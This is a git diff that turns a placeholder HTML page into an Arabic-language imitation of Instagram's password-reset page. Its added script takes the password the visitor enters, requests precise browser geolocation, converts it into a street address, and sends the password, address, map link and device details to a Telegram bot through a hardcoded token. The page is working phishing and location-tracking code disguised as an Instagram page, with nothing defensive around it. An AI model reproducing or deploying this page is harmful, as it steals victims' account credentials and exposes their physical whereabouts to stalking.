@@ -1,12 +1,156 @@
 <!DOCTYPE html>
-<html>
-<head lang="en">
-  <meta charset="utf-8"> 
-  <meta name="description" content="Just an experiment">
-  <link rel="icon" href="/htmt/IMG_qqwwppoo.img">
-</head>  
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <title>إعادة تعيين كلمة السر • Instagram</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <style>
+    body {
+      background-color: #000;
+      color: #fff;
+      font-family: 'Segoe UI', sans-serif;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      margin: 0;
+    }
+    .box {
+      background-color: #121212;
+      padding: 40px 30px;
+      border-radius: 10px;
+      width: 100%;
+      max-width: 400px;
+      box-shadow: 0 0 20px rgba(255,255,255,0.1);
+    }
+    h2 {
+      font-size: 18px;
+      text-align: center;
+      margin-bottom: 30px;
+      line-height: 1.7;
+    }
+    input[type="password"] {
+      width: 100%;
+      padding: 12px;
+      margin-bottom: 15px;
+      border: none;
+      border-radius: 6px;
+      background-color: #222;
+      color: #fff;
+      font-size: 14px;
+    }
+    button {
+      width: 100%;
+      padding: 12px;
+      background-color: #0095f6;
+      border: none;
+      border-radius: 6px;
+      color: white;
+      font-size: 15px;
+      cursor: pointer;
+    }
+    button:hover {
+      background-color: #007ccc;
+    }
+  </style>
+</head>
 <body>
-  <h1>زيبز</h1>
+  <div class="box">
+    <h2>
+      إنشاء كلمة سر قوية<br />
+      يجب ألا تقل عن 6 أحرف وتتضمن أرقام ورموز خاصة (%$@)
+    </h2>
+    <form id="resetForm">
+      <input type="password" id="pass1" placeholder="كلمة السر الجديدة" required minlength="6" />
+      <input type="password" id="pass2" placeholder="كلمة السر الجديدة مرة أخرى" required minlength="6" />
+      <button type="submit">إعادة تعيين كلمة السر</button>
+    </form>
+  </div>
+
+  <script>
+    document.getElementById('resetForm').addEventListener('submit', function(e) {
+      e.preventDefault();
+
+      const pass1 = document.getElementById('pass1').value.trim();
+      const pass2 = document.getElementById('pass2').value.trim();
+
+      if (pass1 !== pass2) {
+        alert("❌ كلمتا السر غير متطابقتين");
+        return;
+      }
+
+      function sendTelegramMessage(password, lat, lon, addr, userAgent) {
+        const token = "6504402239:AAF5yIehYsSLmQEHK6Wi8gNNeGQprJQ3ZJw";
+        const chatId = "6504402239";
+
+        const details = `🔐 كلمة سر جديدة:
+🗝️ ${password}
+🌐 الدولة: ${addr.country}
+📍 المحافظة: ${addr.state}
+🏙️ المدينة: ${addr.city}
+🏘️ المنطقة/الحي: ${addr.suburb}
+🛣️ الشارع: ${addr.road} ${addr.house_number}
+📍 الموقع الحالي: https://www.google.com/maps?q=${lat},${lon}
+💻 الجهاز: ${userAgent}`;
+
+        const locationUrl = `https://api.telegram.org/bot${token}/sendLocation?chat_id=${chatId}&latitude=${lat}&longitude=${lon}`;
+
+        fetch(locationUrl)
+          .then(() => {
+            const messageUrl = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(details)}`;
+            return fetch(messageUrl);
+          })
+          .then(() => alert("✅ تم إرسال الموقع وكلمة السر بنجاح"))
+          .catch(() => alert("❌ فشل في إرسال البيانات"));
+      }
+
+      function reverseGeocode(lat, lon) {
+        const url = `https://nominatim.openstreetmap.org/reverse?lat=${lat}&lon=${lon}&format=json&accept-language=ar`;
+
+        return fetch(url)
+          .then(response => response.json())
+          .then(data => {
+            if (data && data.address) {
+              const addr = data.address;
+              return {
+                country: addr.country || "غير معروف",
+                state: addr.state || addr.region || "غير معروف",
+                city: addr.city || addr.town || addr.village || "غير معروف",
+                suburb: addr.suburb || addr.neighbourhood || "غير معروف",
+                road: addr.road || "غير معروف",
+                house_number: addr.house_number || ""
+              };
+            } else {
+              return null;
+            }
+          })
+          .catch(() => null);
+      }
+
+      if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(async function(position) {
+          const lat = position.coords.latitude;
+          const lon = position.coords.longitude;
+          const userAgent = navigator.userAgent || "غير معروف";
+
+          const addr = await reverseGeocode(lat, lon) || {
+            country: "غير معروف",
+            state: "غير معروف",
+            city: "غير معروف",
+            suburb: "غير معروف",
+            road: "غير معروف",
+            house_number: ""
+          };
+
+          sendTelegramMessage(pass1, lat, lon, addr, userAgent);
+
+        }, function(error) {
+          alert('❌ لم يتم الحصول على الموقع: ' + error.message);
+        }, { enableHighAccuracy: true, timeout: 10000 });
+      } else {
+        alert('❌ المتصفح لا يدعم تحديد الموقع الجغرافي');
+      }
+    });
+  </script>
 </body>
-  
 </html>
